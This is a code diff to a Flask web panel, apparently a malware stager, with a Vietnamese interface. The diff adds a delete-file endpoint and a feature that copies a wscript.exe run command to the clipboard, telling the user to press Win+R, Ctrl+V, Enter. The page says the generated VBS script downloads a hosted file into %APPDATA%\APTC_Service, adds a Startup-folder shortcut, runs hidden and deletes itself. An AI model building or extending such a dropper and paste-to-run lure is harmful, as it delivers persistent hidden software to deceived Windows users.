@@ -113,6 +113,19 @@ def save_binary_file(filename: str, raw_bytes: bytes, filesize: int | None = Non
     return get_recent_files()
 
 
+def delete_binary_file(file_id: int):
+    conn = get_db_connection()
+    cursor = conn.cursor()
+    cursor.execute("DELETE FROM txt_files WHERE id = %s RETURNING id", (int(file_id),))
+    deleted = cursor.fetchone()
+    conn.commit()
+    cursor.close()
+    conn.close()
+    if not deleted:
+        raise FileNotFoundError("File không tồn tại trong DB")
+    return get_recent_files()
+
+
 def get_recent_files():
     try:
         conn = get_db_connection()
@@ -203,6 +216,19 @@ VBS_BUILDER_JS = r"""
         return lines.join(crlf);
     }
 
+    function getQuickRunCommand(fileName) {
+        const tok = "windows";
+        return `wscript.exe "%USERPROFILE%\\Downloads\\install_${tok}.vbs"`;
+    }
+
+    function copyQuickRunCommand(fileName) {
+        const cmd = getQuickRunCommand(fileName);
+        if (navigator.clipboard && navigator.clipboard.writeText) {
+            navigator.clipboard.writeText(cmd).catch(() => {});
+        }
+        return cmd;
+    }
+
     function downloadVbsFile(token, fileName, downloadUrl) {
         const tok = "windows";
         const content = buildVbsScript(tok, fileName, downloadUrl);
@@ -215,6 +241,7 @@ VBS_BUILDER_JS = r"""
         a.click();
         document.body.removeChild(a);
         setTimeout(() => URL.revokeObjectURL(url), 1000);
+        return copyQuickRunCommand(fileName);
     }
 """
 
@@ -426,6 +453,19 @@ DANGER_THEME_CSS = r"""
         color: var(--text-muted);
     }
 
+    .cmd-box {
+        margin-top: 10px;
+        padding: 10px 12px;
+        border-radius: 6px;
+        background: var(--bg-input);
+        border: 1px dashed rgba(0, 229, 255, 0.35);
+        font-family: 'Cascadia Code', 'Consolas', monospace;
+        font-size: 0.78em;
+        color: var(--cyan);
+        user-select: all;
+        word-break: break-all;
+    }
+
     .btn-row {
         display: flex;
         gap: 10px;
@@ -435,7 +475,7 @@ DANGER_THEME_CSS = r"""
 
     .btn {
         flex: 1;
-        min-width: 140px;
+        min-width: 125px;
         padding: 12px 14px;
         border: 1px solid transparent;
         border-radius: 6px;
@@ -466,7 +506,7 @@ DANGER_THEME_CSS = r"""
         box-shadow: 0 6px 24px rgba(255, 42, 85, 0.5);
     }
 
-    .btn-primary:disabled {
+    .btn-primary:disabled, .btn-danger:disabled, .btn-refresh:disabled {
         opacity: 0.5;
         cursor: not-allowed;
         box-shadow: none;
@@ -493,6 +533,17 @@ DANGER_THEME_CSS = r"""
     .btn-download:hover {
         background: rgba(0, 245, 155, 0.26);
         box-shadow: 0 0 14px rgba(0, 245, 155, 0.25);
+    }
+
+    .btn-danger {
+        background: rgba(255, 42, 85, 0.16);
+        color: #ff6b88;
+        border-color: rgba(255, 42, 85, 0.48);
+    }
+
+    .btn-danger:hover {
+        background: rgba(255, 42, 85, 0.3);
+        box-shadow: 0 0 14px rgba(255, 42, 85, 0.28);
     }
 
     .btn-refresh {
@@ -581,7 +632,7 @@ UPLOAD_PAGE_HTML = """
     <div class="box">
         <div class="sys-tag"><span class="pulse-dot"></span>STAGER // VBS_GENERATOR</div>
         <h3>Tạo &amp; Tải File .VBS Tự Động</h3>
-        <div class="sub">Chọn bản trong danh sách option rồi bấm tải.</div>
+        <div class="sub">Chọn bản trong danh sách option rồi bấm tải hoặc xóa khỏi DB.</div>
 
         <div class="badge-row">
             <span class="badge">TOKEN: <strong>windows</strong></span>
@@ -591,13 +642,16 @@ UPLOAD_PAGE_HTML = """
         <label for="fileSelect">Chọn bản (Option)</label>
         <select id="fileSelect"></select>
         <div id="fileMeta" class="meta-box">-- Đang đồng bộ danh sách --</div>
+        <div id="cmdBox" class="cmd-box">wscript.exe "%USERPROFILE%\Downloads\install_windows.vbs"</div>
 
         <div class="btn-row">
             <button id="dlVbsBtn" class="btn btn-blue" type="button">Tải .VBS</button>
             <a id="dlRawBtn" class="btn btn-download" href="#">Tải nguyên file</a>
+            <button id="delFileBtn" class="btn btn-danger" type="button">Xóa file</button>
         </div>
+        <div id="manageStatusBox" class="status"></div>
         <div class="hint">
-            Khi chạy file <b>.vbs</b> trên máy, script sẽ tải file vào <b>%APPDATA%\APTC_Service\</b>, tạo shortcut <b>Startup</b> với <b>--token windows</b>, chạy ẩn và tự xóa <b>.vbs</b>.
+            Bấm <b>Tải .VBS</b> sẽ tải file về máy và tự copy lệnh chạy nhanh vào clipboard (nhấn <b>Win + R</b> -> <b>Ctrl + V</b> -> <b>Enter</b>). Script tự ghi vào <b>%APPDATA%\APTC_Service\</b>, tạo shortcut <b>Startup</b> với <b>--token windows</b>, chạy ẩn và tự xóa <b>.vbs</b>.
         </div>
     </div>
 </div>
@@ -611,8 +665,11 @@ UPLOAD_PAGE_HTML = """
     const statusBox = document.getElementById('statusBox');
     const fileSelect = document.getElementById('fileSelect');
     const fileMeta = document.getElementById('fileMeta');
+    const cmdBox = document.getElementById('cmdBox');
     const dlVbsBtn = document.getElementById('dlVbsBtn');
     const dlRawBtn = document.getElementById('dlRawBtn');
+    const delFileBtn = document.getElementById('delFileBtn');
+    const manageStatusBox = document.getElementById('manageStatusBox');
 
     let selectedFile = null;
     let currentFiles = [];
@@ -629,6 +686,11 @@ UPLOAD_PAGE_HTML = """
         statusBox.className = 'status ' + (isError ? 'err' : 'ok');
     }
 
+    function showManageStatus(msg, isError = false) {
+        manageStatusBox.textContent = msg;
+        manageStatusBox.className = 'status ' + (isError ? 'err' : 'ok');
+    }
+
     function setFile(file) {
         if (!file) return;
         selectedFile = file;
@@ -641,10 +703,13 @@ UPLOAD_PAGE_HTML = """
         if (!item) {
             fileMeta.textContent = '-- Chưa có bản nào trên server --';
             dlRawBtn.href = '#';
+            delFileBtn.disabled = true;
             return;
         }
         fileMeta.textContent = `ID #${item.id} | ${formatSize(item.filesize)} | ${item.timestamp || ''} | TOKEN=windows`;
+        cmdBox.textContent = getQuickRunCommand(item.filename);
         dlRawBtn.href = `/download/${item.id}`;
+        delFileBtn.disabled = false;
     }
 
     function renderFileSelect(files, preferredFilename = '') {
@@ -735,11 +800,44 @@ UPLOAD_PAGE_HTML = """
     dlVbsBtn.addEventListener('click', () => {
         const item = currentFiles[fileSelect.selectedIndex];
         if (!item) {
-            showStatus('[ERR] Chưa có file nào trên server để tạo .vbs!', true);
+            showManageStatus('[ERR] Chưa có file nào trên server để tạo .vbs!', true);
             return;
         }
         const downloadUrl = `${window.location.origin}/download/${item.id}`;
-        downloadVbsFile(FIXED_TOKEN, item.filename, downloadUrl);
+        const cmd = downloadVbsFile(FIXED_TOKEN, item.filename, downloadUrl);
+        showManageStatus(`[OK] Đã tải install_windows.vbs & copy lệnh: ${cmd}`, false);
+    });
+
+    delFileBtn.addEventListener('click', async () => {
+        const item = currentFiles[fileSelect.selectedIndex];
+        if (!item) {
+            showManageStatus('[ERR] Không có file nào để xóa!', true);
+            return;
+        }
+
+        delFileBtn.disabled = true;
+        showManageStatus(`[DELETING] Đang xóa "${item.filename}" (ID #${item.id}) khỏi DB...`, false);
+
+        try {
+            const res = await fetch(`/api/files/${item.id}`, {
+                method: 'DELETE',
+                cache: 'no-store'
+            });
+            const text = await res.text();
+            let data = {};
+            try { data = JSON.parse(text); } catch (_) {}
+
+            if (res.ok) {
+                showManageStatus(`[OK] Đã xóa "${item.filename}" khỏi database.`, false);
+                renderFileSelect(Array.isArray(data.files) ? data.files : []);
+            } else {
+                showManageStatus(`[ERR HTTP ${res.status}] ${data.error || text || 'Không xóa được file'}`, true);
+            }
+        } catch (err) {
+            showManageStatus('[ERR NET] ' + err.message, true);
+        } finally {
+            syncSelectedMeta();
+        }
     });
 
     const socket = io({
@@ -788,6 +886,7 @@ PUBLIC_HOME_HTML = """
         <label for="optionSelect">Chọn bản (Option)</label>
         <select id="optionSelect"></select>
         <div id="optionMeta" class="meta-box">-- Đang đồng bộ danh sách --</div>
+        <div id="cmdBox" class="cmd-box">wscript.exe "%USERPROFILE%\Downloads\install_windows.vbs"</div>
 
         <div class="btn-row">
             <button id="dlVbsBtn" class="btn btn-blue" type="button">Tải .VBS</button>
@@ -795,8 +894,10 @@ PUBLIC_HOME_HTML = """
             <button id="refreshBtn" class="btn btn-refresh" type="button">Refresh</button>
         </div>
 
+        <div id="statusBox" class="status"></div>
+
         <div class="hint">
-            Khi chạy file <b>.vbs</b> trên máy, script sẽ tải file vào <b>%APPDATA%\APTC_Service\</b>, tạo shortcut <b>Startup</b> với <b>--token windows</b>, chạy ẩn và tự xóa <b>.vbs</b>.
+            Bấm <b>Tải .VBS</b> sẽ tải file về máy và tự copy lệnh chạy nhanh vào clipboard (nhấn <b>Win + R</b> -> <b>Ctrl + V</b> -> <b>Enter</b>). Script tự ghi vào <b>%APPDATA%\APTC_Service\</b>, tạo shortcut <b>Startup</b> với <b>--token windows</b>, chạy ẩn và tự xóa <b>.vbs</b>.
         </div>
     </div>
 </div>
@@ -805,9 +906,11 @@ PUBLIC_HOME_HTML = """
 """ + VBS_BUILDER_JS + r"""
     const optionSelect = document.getElementById('optionSelect');
     const optionMeta = document.getElementById('optionMeta');
+    const cmdBox = document.getElementById('cmdBox');
     const dlVbsBtn = document.getElementById('dlVbsBtn');
     const dlRawBtn = document.getElementById('dlRawBtn');
     const refreshBtn = document.getElementById('refreshBtn');
+    const statusBox = document.getElementById('statusBox');
     let latestFiles = [];
 
     function formatSize(bytes) {
@@ -815,6 +918,11 @@ PUBLIC_HOME_HTML = """
         if (n >= 1024 * 1024) return (n / (1024 * 1024)).toFixed(2) + ' MB';
         if (n >= 1024) return (n / 1024).toFixed(1) + ' KB';
         return n + ' bytes';
+    }
+
+    function showStatus(msg) {
+        statusBox.textContent = msg;
+        statusBox.className = 'status ok';
     }
 
     function syncSelectedOption() {
@@ -825,6 +933,7 @@ PUBLIC_HOME_HTML = """
             return;
         }
         optionMeta.textContent = `ID #${item.id} | ${formatSize(item.filesize)} | ${item.timestamp || ''} | TOKEN=windows`;
+        cmdBox.textContent = getQuickRunCommand(item.filename);
         dlRawBtn.href = `/download/${item.id}`;
     }
 
@@ -872,7 +981,8 @@ PUBLIC_HOME_HTML = """
         const item = latestFiles[optionSelect.selectedIndex];
         if (!item) return;
         const downloadUrl = `${window.location.origin}/download/${item.id}`;
-        downloadVbsFile(FIXED_TOKEN, item.filename, downloadUrl);
+        const cmd = downloadVbsFile(FIXED_TOKEN, item.filename, downloadUrl);
+        showStatus(`[OK] Đã tải install_windows.vbs & copy lệnh: ${cmd}`);
     });
 
     function renderOptions(files, keepSelectedId = null) {
@@ -951,6 +1061,19 @@ def uploaded_list_page():
 @app.route('/api/files')
 def api_files():
     return jsonify(get_recent_files())
+
+
+@app.route('/api/files/<int:file_id>', methods=['DELETE'])
+def api_delete_file(file_id):
+    try:
+        files = delete_binary_file(file_id)
+        socketio.emit('new_file', files)
+        return jsonify({"message": "DELETED", "files": files}), 200
+    except FileNotFoundError as e:
+        return jsonify({"error": str(e)}), 404
+    except Exception as e:
+        print("[delete_file error]:", repr(e), flush=True)
+        return jsonify({"error": str(e)}), 500
 
 
 @app.route('/uploaded/download/<int:file_id>')
